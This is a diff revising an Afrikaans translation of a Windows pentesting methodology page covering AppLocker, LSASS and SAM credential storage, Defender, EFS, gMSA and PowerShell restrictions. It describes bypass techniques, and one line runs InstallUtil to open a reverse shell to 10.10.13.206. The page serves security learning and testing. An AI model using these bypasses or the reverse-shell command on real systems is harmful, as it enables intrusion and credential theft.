@@ -4,14 +4,14 @@
 
 ## <span class="translation-source-anchor" id="applocker-policy"></span>AppLocker-beleid
 
-’n Toepassingswitlys is ’n lys van goedgekeurde sagtewaretoepassings of uitvoerbare lêers wat op ’n stelsel teenwoordig mag wees en daarop mag loop. Die doel is om die omgewing te beskerm teen skadelike wanware en sagteware wat nie goedgekeur is nie en nie by ’n organisasie se spesifieke sakebehoeftes pas nie.
+’n Toepassingswitlys is ’n lys van goedgekeurde sagtewaretoepassings of uitvoerbare lêers wat op ’n stelsel teenwoordig mag wees en daarop uitgevoer mag word. Die doel is om die omgewing te beskerm teen skadelike wanware en sagteware wat nie goedgekeur is nie en nie aan ’n organisasie se spesifieke sakebehoeftes voldoen nie.
 
-[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) is Microsoft se **toepassingswitlysoplossing** en gee stelsel- administrateurs beheer oor **watter toepassings en lêers gebruikers kan laat loop**. Dit bied **fynkorrelbeheer** oor uitvoerbare lêers, skrifte, Windows-installeerderlêers, DLL’s, verpakte toepassings en installeerders vir verpakte toepassings.\
-Dit is algemeen dat organisasies **cmd.exe en PowerShell.exe blokkeer** en skryftoegang tot sekere gidse beperk, **maar dit alles kan omseil word**.
+[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) is Microsoft se **oplossing vir toepassingswitlyste** en gee stelsel administrateurs beheer oor **watter toepassings en lêers gebruikers kan uitvoer**. Dit bied **fyn beheer** oor uitvoerbare lêers, skrifte, Windows-installeerderlêers, DLL’s, verpakte toepassings en installeerders vir verpakte toepassings.\
+Dit is algemeen dat organisasies **cmd.exe en PowerShell.exe blokkeer** en skryftoegang tot sekere gidse beperk, **maar dit kan alles omseil word**.
 
 ### <span class="translation-source-anchor" id="check"></span>Kontroleer
 
-Kyk watter lêers/uitbreidings op die swartlys/witlys is:
+Kyk watter lêers/-uitbreidings op die swartlys/witlys is:
 
 ```bash
 Get-ApplockerPolicy -Effective -xml
@@ -47,7 +47,7 @@ Hierdie registerpad bevat die konfigurasies en beleide wat deur AppLocker toegep
 
 ### <span class="translation-source-anchor" id="bypass"></span>Omseiling
 
-- Nuttige **skryfbare vouers** om AppLocker-beleid te omseil: As AppLocker toelaat dat enigiets binne `C:\Windows\System32` of `C:\Windows` uitgevoer word, is daar **skryfbare vouers** wat jy kan gebruik om dit te **omseil**.
+- Nuttige **skryfbare vouers** om AppLocker-beleid te omseil: As AppLocker toelaat dat enigiets binne `C:\Windows\System32` of `C:\Windows` uitgevoer word, is daar **skryfbare vouers** wat jy kan gebruik om dit **te omseil**.
 
 ```
 C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys
@@ -56,32 +56,32 @@ C:\Windows\Tasks
 C:\windows\tracing
 ```
 
-- Algemeenlik **vertroude** [**“LOLBAS-”**](https://lolbas-project.github.io/)-binêre lêers kan ook nuttig wees om AppLocker te omseil.
-- **Swak geskryfde reëls kan ook omseil word**
-  - Byvoorbeeld, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**, kan jy enige plek ’n **gids met die naam `allowed`** skep en dit sal toegelaat word.
-  - Organisasies fokus ook dikwels daarop om die **`%System32%\WindowsPowerShell\v1.0\powershell.exe`-uitvoerbare lêer te blokkeer**, maar vergeet van die **ander** [**liggings van PowerShell-uitvoerbare lêers**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), soos `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` of `PowerShell_ISE.exe`.
-- **DLL-afdwinging word baie selde geaktiveer** weens die bykomende las wat dit op ’n stelsel kan plaas, en die hoeveelheid toetsing wat nodig is om te verseker dat niks breek nie. Daarom sal die gebruik van **DLL’s as agterdeure help om AppLocker te omseil**.
-- Jy kan [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) of [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) gebruik om **Powershell** -kode in enige proses uit te voer en AppLocker te omseil. Vir meer inligting, kyk na: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+- Algemeen **vertroude** [**"LOLBAS'e"**](https://lolbas-project.github.io/)-binêre lêers kan ook nuttig wees om AppLocker te omseil.
+- **Swak opgestelde reëls kan ook omseil word**
+  - Byvoorbeeld, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**, jy kan enige plek ’n **lêergids met die naam `allowed`** skep, en dit sal toegelaat word.
+  - Organisasies fokus ook dikwels daarop om die **uitvoerbare lêer `%System32%\WindowsPowerShell\v1.0\powershell.exe` te blokkeer**, maar vergeet van die **ander** [**liggings van PowerShell-uitvoerbare lêers**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), soos `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` of `PowerShell_ISE.exe`.
+- **DLL-afdwinging word baie selde geaktiveer** weens die bykomende las wat dit op ’n stelsel kan plaas en die hoeveelheid toetsing wat nodig is om te verseker dat niks breek nie. Deur dus **DLL’s as agterdeure te gebruik, kan AppLocker omseil word**.
+- Jy kan [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) of [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) gebruik om **PowerShell** -kode in enige proses uit te voer en AppLocker te omseil. Vir meer inligting, kyk na: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
-## <span class="translation-source-anchor" id="credentials-storage"></span>Berging van aanmeldbesonderhede
+## <span class="translation-source-anchor" id="credentials-storage"></span>Berging van aanmeldbewyse
 
 ### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>Sekuriteitsrekeningbestuurder (SAM)
 
-Plaaslike aanmeldbesonderhede is in hierdie lêer beskikbaar; die wagwoorde is gehash.
+Plaaslike aanmeldbewyse is in hierdie lêer; die wagwoorde is gehash.
 
-### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Plaaslike sekuriteitsowerheid (LSA) – LSASS
+### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Plaaslike sekuriteitsowerheid (LSA) - LSASS
 
-Die **aanmeldbesonderhede** (gehash) word om redes van enkelaanmelding in die **geheue** van hierdie substelsel **gestoor** .\
-**LSA** administreer die plaaslike **sekuriteitsbeleid** (wagwoordbeleid, gebruikerstoestemmings...), **stawing**, **toegangstokens**...\
-LSA sal die een wees wat die verskafte aanmeldbesonderhede in die **SAM** -lêer **kontroleer** (vir ’n plaaslike aanmelding) en met die **domeinbeheerder** **kommunikeer** om ’n domeingebruiker te staaf.
+Die **bewyse** (gehash) word om enkel-aanmelding moontlik te maak in die **geheue** van hierdie substelsel **gestoor** .\
+**LSA** administreer die plaaslike **sekuriteitsbeleid** (wagwoordbeleid, gebruikertoestemmings...), **verifikasie**, **toegangstekens**...\
+LSA sal die een wees wat die verskafte geloofsbriewe in die **SAM** -lêer sal **nagaan** (vir ’n plaaslike aanmelding) en met die **domeinbeheerder** sal **kommunikeer** om ’n domeingebruiker te verifieer.
 
-Die **aanmeldbesonderhede** word in die **LSASS-proses** **gestoor** : Kerberos-kaartjies, NT- en LM-hashes, maklik ontsyferbare wagwoorde.
+Die **geloofsbriewe** word in die **LSASS-proses** **gestoor** : Kerberos-kaartjies, NT- en LM-hashes, maklik ontsyferbare wagwoorde.
 
 ### <span class="translation-source-anchor" id="lsa-secrets"></span>LSA-geheime
 
-LSA kan sekere aanmeldbesonderhede op skyf stoor:
+LSA kan sommige geloofsbriewe op skyf stoor:
 
-- Wagwoord van die rekenaarrekening in Active Directory (onbereikbare domeinbeheerder).
+- Wagwoord van die rekenaarrekening in Active Directory (domeinbeheerder nie bereikbaar nie).
 - Wagwoorde van Windows-diensrekeninge
 - Wagwoorde vir geskeduleerde take
 - Meer (wagwoord van IIS-toepassings...)
@@ -92,11 +92,11 @@ Dit is die databasis van Active Directory. Dit kom slegs op domeinbeheerders voo
 
 ## <span class="translation-source-anchor" id="defender"></span>Verdediger
 
-[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) is ’n antivirusprogram wat beskikbaar is in Windows 10 en Windows 11, en in weergawes van Windows Server. Dit **blokkeer** algemene pentestoetsnutsmiddels soos **`WinPEAS`**. Daar is egter maniere om **hierdie beskermings te omseil**.
+[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) is ’n antivirusprogram wat in Windows 10 en Windows 11, asook in weergawes van Windows Server, beskikbaar is. Dit **blokkeer** algemene pentestoerusting soos **`WinPEAS`**. Daar is egter maniere om hierdie **beskerming te omseil**.
 
 ### <span class="translation-source-anchor" id="check-1"></span>Kontroleer
 
-Om die **status** van **Defender** na te gaan, kan jy die PS-cmdlet **`Get-MpComputerStatus`** uitvoer (kyk na die waarde van **`RealTimeProtectionEnabled`** om te bepaal of dit aktief is):
+Om die **Defender** -**status** na te gaan, kan jy die PS-cmdlet **`Get-MpComputerStatus`** uitvoer (kyk na die waarde van **`RealTimeProtectionEnabled`** om te sien of dit aktief is):
 
 <pre class="language-powershell"><code class="lang-powershell">PS C:\> Get-MpComputerStatus
 
@@ -115,7 +115,7 @@ NISEngineVersion                : 0.0.0.0
 PSComputerName                  :
 </code></pre>
 
-Om dit te lys, kan jy ook uitvoer:
+Om dit te enumereer, kan jy ook die volgende uitvoer:
 
 ```bash
 WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
@@ -128,27 +128,27 @@ sc query windefend
 
 ## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>Geënkripteerde lêerstelsel (EFS)
 
-EFS beveilig lêers deur middel van enkripsie, met ’n **simmetriese sleutel** wat bekend staan as die **lêerenkripsiesleutel (FEK)**. Hierdie sleutel word met die gebruiker se **publieke sleutel** geënkripteer en in die lêer se NTFS-`$EFS`-metadata (`$LOGGED_UTILITY_STREAM`) gestoor, **nie** in ’n gewone `$DATA`-alternatiewe datastroom nie.<sup>[[10]](#references)</sup> Wanneer dekripsie nodig is, word die FEK met die ooreenstemmende **private sleutel** van die gebruiker se digitale sertifikaat ontsluit. ’n Gekonfigureerde dataherstelagent (DRA) het ’n afsonderlike geënkripteerde kopie van die FEK in die dataherstelveld.<sup>[[13]](#references)</sup>
+EFS beveilig lêers deur enkripsie te gebruik, met behulp van ’n **simmetriese sleutel** bekend as die **lêerenkripsiesleutel (FEK)**. Hierdie sleutel word met die gebruiker se **publieke sleutel** geënkripteer en in die lêer se NTFS-`$EFS`-metadata (`$LOGGED_UTILITY_STREAM`) gestoor, **nie** in ’n gewone `$DATA`-alternatiewe datastroom nie.<sup>[[10]](#references)</sup> Wanneer dekripsie nodig is, word die FEK met die ooreenstemmende **private sleutel** van die gebruiker se digitale sertifikaat ontsluit. ’n Gekonfigureerde dataherstelagent (DRA) het ’n afsonderlike geënkripteerde kopie van die FEK in die dataherstelveld.<sup>[[13]](#references)</sup>
 
-**Dekripsiescenario’s sonder gebruikerinisiasie** sluit in:
+**Dekripsiescenario’s sonder dat die gebruiker dit begin** sluit in:
 
-- Wanneer lêers of vouers na ’n lêerstelsel sonder EFS, soos [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), verskuif word, word hulle outomaties gedekripteer.
-- Geënkripteerde lêers wat via die SMB/CIFS-protokol oor die netwerk gestuur word, word voor versending gedekripteer.
+- Wanneer lêers of vouers na ’n nie-EFS-lêerstelsel, soos [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), verskuif word, word hulle outomaties gedekripteer.
+- Geënkripteerde lêers wat oor die netwerk via die SMB/CIFS-protokol gestuur word, word voor versending gedekripteer.
 
 Hierdie enkripsiemetode bied die eienaar **deursigtige toegang** tot geënkripteerde lêers. Om bloot die eienaar se wagwoord te verander en aan te meld, sal egter nie dekripsie moontlik maak nie.
 
 **Belangrike punte**:
 
-- EFS gebruik ’n simmetriese FEK wat met die gebruiker se publieke sleutel geënkripteer word.
+- EFS gebruik ’n simmetriese FEK wat met die gebruiker se publieke sleutel geënkripteer is.
 - Dekripsie gebruik die gebruiker se private sleutel om toegang tot die FEK te verkry.
 - Outomatiese dekripsie vind onder spesifieke omstandighede plaas, soos wanneer na FAT32 gekopieer word of tydens netwerkversending.
-- Die eienaar kan sonder verdere stappe toegang tot geënkripteerde lêers verkry.
+- Die eienaar kan sonder bykomende stappe toegang tot geënkripteerde lêers verkry.
 
-### <span class="translation-source-anchor" id="check-efs-info"></span>Kontroleer EFS-inligting
+### <span class="translation-source-anchor" id="check-efs-info"></span>Gaan EFS-inligting na
 
 Moenie aflei dat EFS gebruik word op grond van `%APPDATA%\Microsoft\Protect` nie: dit stoor DPAPI-meestersleutels vir baie Windows-funksies.<sup>[[19]](#references)</sup> Inspekteer eerder ’n geënkripteerde lêer met `cipher /c "C:\path\file"` om die gebruiker- en herstelsertifikate te lys. `cipher /e` en `cipher /d` enkripteer en dekripteer lêers vir ’n sekuriteitsidentiteit wat die ooreenstemmende private sleutel het.<sup>[[11]](#references)</sup>
 
-### <span class="translation-source-anchor" id="decrypting-efs-files"></span>EFS-lêers dekripteer
+### <span class="translation-source-anchor" id="decrypting-efs-files"></span>Dekripteer EFS-lêers
 
 As `cipher /c` ’n herstelsertifikaat lys en jy die **ooreenstemmende DRA-private sleutel** in ’n PFX-lêer het, voer daardie PFX-lêer in die huidige gebruiker se sertifikaatstoor in, en dekripteer dan die lêer.<sup>[[11]](#references)[[12]](#references)</sup> ’n Nuutgegenereerde DRA-sertifikaat kan nie ouer lêers dekripteer nie: die publieke sleutel daarvan moes reeds ingesluit gewees het toe die lêer geënkripteer is. NTFS-ACL-toegang of die blote terugstelling van ’n rekeningwagwoord verskaf nie die vereiste private sleutel nie.<sup>[[13]](#references)</sup>
 
@@ -158,7 +158,7 @@ certutil -user -importPFX My recovery.pfx
 cipher /d "C:\path\file"
 ```
 
-#### <span class="translation-source-anchor" id="being-authority-system"></span>Om die gesaghebbende stelsel te wees
+#### <span class="translation-source-anchor" id="being-authority-system"></span>As die gesaghebbende stelsel wees
 
 Hierdie benadering vereis dat die **slagoffergebruiker** ’n **proses** op die gasheer laat **loop** . Indien wel, kan jy vanuit ’n `meterpreter`-sessie die gebruiker se prosestoken naboots (`impersonate_token` vanaf `incognito`). Alternatiewelik kan jy `migrate` na die gebruiker se proses.
 
@@ -172,13 +172,13 @@ https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files
 
 ## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Groepbestuurde diensrekeninge (gMSA)
 
-Microsoft het **Groepbestuurde diensrekeninge (gMSA)** ontwikkel om die bestuur van diensrekeninge in IT-infrastrukture te vereenvoudig. Anders as tradisionele diensrekeninge waarvoor die instelling "**Wagwoord verval nooit nie**" dikwels geaktiveer is, bied gMSA's ’n veiliger en makliker bestuurbare oplossing:
+Microsoft het **groepbestuurde diensrekeninge (gMSA)** ontwikkel om die bestuur van diensrekeninge in IT-infrastrukture te vereenvoudig. Anders as tradisionele diensrekeninge waarvoor die instelling "**Wagwoord verval nooit**" dikwels geaktiveer is, bied gMSA’s ’n veiliger en makliker bestuurbare oplossing:
 
 - **Outomatiese wagwoordbestuur**: gMSA's gebruik ’n komplekse wagwoord van 240 grepe wat gewoonlik elke 30 dae verander. Domeinbeheerders lei dit af met behulp van KDS-sleutelmateriaal, wat handmatige wagwoordopdaterings uitskakel.<sup>[[16]](#references)[[20]](#references)</sup>
-- **Verbeterde sekuriteit**: Hierdie rekeninge kan nie uitgesluit word nie en kan nie vir interaktiewe aanmeldings gebruik word nie, wat hul sekuriteit verhoog.
-- **Ondersteuning vir verskeie gashere**: gMSA's kan tussen verskeie gashere gedeel word, wat hulle ideaal maak vir dienste wat op verskeie bedieners loop.
-- **Ondersteuning vir geskeduleerde take**: Anders as bestuurde diensrekeninge, ondersteun gMSA's die uitvoering van geskeduleerde take.
-- **Vereenvoudigde SPN-bestuur**: Die stelsel werk die Service Principal Name (SPN) outomaties by wanneer die rekenaar se sAMaccount-besonderhede of DNS-naam verander, wat SPN-bestuur vereenvoudig.
+- **Verbeterde sekuriteit**: Hierdie rekeninge kan nie gesluit word nie en kan nie vir interaktiewe aanmeldings gebruik word nie, wat hul sekuriteit verbeter.
+- **Ondersteuning vir verskeie gashere**: gMSA’s kan oor verskeie gashere gedeel word, wat hulle ideaal maak vir dienste wat op verskeie bedieners loop.
+- **Vermoë om geskeduleerde take uit te voer**: Anders as bestuurde diensrekeninge, ondersteun gMSA's die uitvoering van geskeduleerde take.
+- **Vereenvoudigde SPN-bestuur**: Die stelsel werk die dienshoofnaam (SPN) outomaties by wanneer daar veranderinge aan die rekenaar se sAMaccount-besonderhede of DNS-naam is, wat SPN-bestuur vereenvoudig.
 
 ’n Domeinbeheerder stel die LDAP-kenmerk _**msDS-ManagedPassword**_ saam wanneer dit gelees word, op grond van wagwoordmateriaal wat van KDS afgelei is; die waarde is nie ’n onafhanklik gestoorde wagwoord nie. Dit verander gewoonlik elke 30 dae.<sup>[[20]](#references)</sup> Die teruggestuurde [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e) is **nie ’n geënkripteerde wagwoord nie**: die `CurrentPassword`-veld daarvan bevat die wagwoord in gewone teks.<sup>[[14]](#references)</sup> Toegang word teen `msDS-GroupMSAMembership` nagegaan, dus val enige prinsipaal aan wie herwinningsregte toegeken is binne die bestek, nie net administrateurs of die diensgashere nie.<sup>[[15]](#references)</sup> Die LDAP-verbinding moet vertroulikheid bied, byvoorbeeld deur LDAPS of SASL-seëling.<sup>[[20]](#references)</sup>
 
@@ -186,7 +186,7 @@ Raadpleeg [Golden gMSA/dMSA](active-directory-methodology/golden-dmsa-gmsa.md) v
 
 ![https://cube0x0.github.io/Relaying-for-gMSA/](../images/asd1.png)<sup>[[3]](#references)</sup>
 
-Jy kan hierdie wagwoord lees met [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)**:**
+Jy kan hierdie wagwoord lees met [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader):
 
 ```
 /GMSAPasswordReader --AccountName jkohler
@@ -208,7 +208,7 @@ active-directory-methodology/laps.md
 
 ## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>PS-beperkte taalmodus
 
-PowerShell se [**Beperkte taalmodus**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **sluit baie van die funksies af** wat nodig is om PowerShell doeltreffend te gebruik, soos die blokkering van COM-objekte, die toelating van slegs goedgekeurde .NET-tipes, XAML-gebaseerde werkvloeie, PowerShell-klasse en meer.
+PowerShell [**Beperkte taalmodus**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **sluit baie van die funksies af** wat nodig is om PowerShell doeltreffend te gebruik, soos die blokkering van COM-objekte, die toelating van slegs goedgekeurde .NET-tipes, XAML-gebaseerde werkvloeie, PowerShell-klasse en meer.
 
 ### <span class="translation-source-anchor" id="check-2"></span>**Kontroleer**
 
@@ -222,7 +222,7 @@ $ExecutionContext.SessionState.LanguageMode
 `powershell.exe -Version 2` was ’n verouderde afgraderingsmetode, en het slegs gewerk op gashere waarop die opsionele PowerShell 2-enjin geïnstalleer was. Dit is nie meer ingesluit in opgedateerde Windows 11 24H2 of Windows Server 2025 nie; moenie dit as ’n huidige CLM-omseiling beskou nie.<sup>[[17]](#references)</sup> Onder toepassingsbeheer laat PowerShell onbetroubare kode in Beperkte taal loop, terwyl skrifte wat deur die beleid vertrou word, in Volledige taal kan loop.<sup>[[18]](#references)</sup>
 
 Vir ouer konfigurasies kan jy [**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM) gebruik.\
-**Om dit te kan saamstel, sal jy dalk moet** **** _**’n verwysing byvoeg**_ -> _blaai_ ->_blaai_ -> voeg by `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` en **verander die projek na .Net4.5**.
+**Om dit te kompileer, moet jy dalk** **’n** _**Verwysing byvoeg**_ -> _Deurblaai_ ->_Deurblaai_ -> voeg by `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` en **verander die projek na .Net4.5**.
 
 #### <span class="translation-source-anchor" id="direct-bypass"></span>Direkte omseiling:
 
@@ -236,7 +236,7 @@ C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogTo
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
 ```
 
-Jy kan [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) of [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) gebruik om **PowerShell** -kode in enige proses uit te voer en die beperkte modus te omseil. Vir meer inligting, kyk na: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+Jy kan [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) of [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) gebruik om **PowerShell-kode uit te voer** in enige proses en die beperkte modus te omseil. Vir meer inligting, kyk na: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="ps-execution-policy"></span>PS-uitvoeringsbeleid
 
@@ -264,30 +264,30 @@ $command = "Write-Host 'My voice is my passport, verify me.'" $bytes = [System.T
 
 Meer inligting is [hier](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)<sup>[[4]](#references)</sup>
 
-## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>Koppelvlak vir sekuriteitsondersteuningsverskaffers (SSPI)
+## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>Sekuriteitsondersteuningsverskaffer-koppelvlak (SSPI)
 
-Dit is die API wat gebruik kan word om gebruikers te verifieer.
+Dit is die API wat gebruik kan word om gebruikers te staaf.
 
 Die SSPI is verantwoordelik daarvoor om die geskikte protokol te vind vir twee masjiene wat wil kommunikeer. Die voorkeurmetode hiervoor is Kerberos. Daarna onderhandel die SSPI oor watter verifikasieprotokol gebruik sal word; hierdie verifikasieprotokolle word Sekuriteitsondersteuningsverskaffers (SSP's) genoem, is op elke Windows-masjien in die vorm van ’n DLL geleë, en albei masjiene moet dieselfde een ondersteun om te kan kommunikeer.
 
-### <span class="translation-source-anchor" id="main-ssps"></span>Belangrikste SSP's
+### <span class="translation-source-anchor" id="main-ssps"></span>Belangrikste SSP’s
 
 - **Kerberos**: Die voorkeurkeuse
   - %windir%\Windows\System32\kerberos.dll
-- **NTLMv1** en **NTLMv2**: Redes vir versoenbaarheid
+- **NTLMv1** en **NTLMv2**: Om redes van verenigbaarheid
   - %windir%\Windows\System32\msv1_0.dll
 - **Digest**: Webbedieners en LDAP; wagwoord in die vorm van ’n MD5-hash
   - %windir%\Windows\System32\Wdigest.dll
 - **Schannel**: SSL en TLS
   - %windir%\Windows\System32\Schannel.dll
-- **Negotiate**: Dit word gebruik om te onderhandel oor die protokol wat gebruik moet word (Kerberos of NTLM, met Kerberos as die verstek)
+- **Negotiate**: Dit word gebruik om te onderhandel oor die protokol wat gebruik moet word (Kerberos of NTLM; Kerberos is die verstekkeuse)
   - %windir%\Windows\System32\lsasrv.dll
 
 #### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>Die onderhandeling kan verskeie metodes of net een aanbied.
 
 ## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC – Gebruikersrekeningbeheer
 
-[Gebruikersrekeningbeheer (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) is ’n kenmerk wat ’n **toestemmingsversoek vir aktiwiteite met verhoogde regte** moontlik maak.
+[Gebruikersrekeningbeheer (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) is ’n kenmerk wat **’n toestemmingsboodskap vir aksies met verhoogde regte** moontlik maak.
 
 {{#ref}}
 authentication-credentials-uac-and-efs/uac-user-account-control.md
